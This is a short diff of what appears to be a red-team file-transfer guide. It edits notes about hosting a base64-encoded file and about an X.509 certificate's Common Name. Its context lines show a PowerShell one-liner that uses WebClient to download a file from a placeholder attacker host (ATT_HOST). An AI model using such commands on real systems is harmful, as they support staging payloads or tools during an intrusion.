@@ -1016,8 +1016,6 @@ $RFILE="testfile_200MB";
 $tmp="${RFILE}.b64"; $res=(New-Object -TypeName System.Net.WebClient).DownloadString("https://${ATT_HOST}:$ATT_PORT$ATT_PATH$tmp");
 ```
 
-**NOTE**: target web server must host base64-encoded version of target file (with `.b64` appended to filename)
-
 **5. [CLIENT] wait for file to finish downloading**
 
 **6. [CLIENT] base64-decode file**
@@ -1066,11 +1064,9 @@ $RFILE="testfile_200MB";
 $tmp="${RFILE}.b64"; $res=(New-Object -TypeName System.Net.WebClient).DownloadString("https://${ATT_HOST}:$ATT_PORT$ATT_PATH$tmp");
 ```
 
-**NOTES**:
-  * target web server must host base64-encoded version of target file (with `.b64` appended to filename)
-  * the X.509 certificate's `Common Name` field must contain, either:
-    * DNS resolvable hostname
-    * IP address of web server
+**NOTE**: the X.509 certificate's `Common Name` field must contain, either:
+  * DNS resolvable hostname
+  * IP address of web server
 
 **6. [CLIENT] wait for file to finish downloading**
 
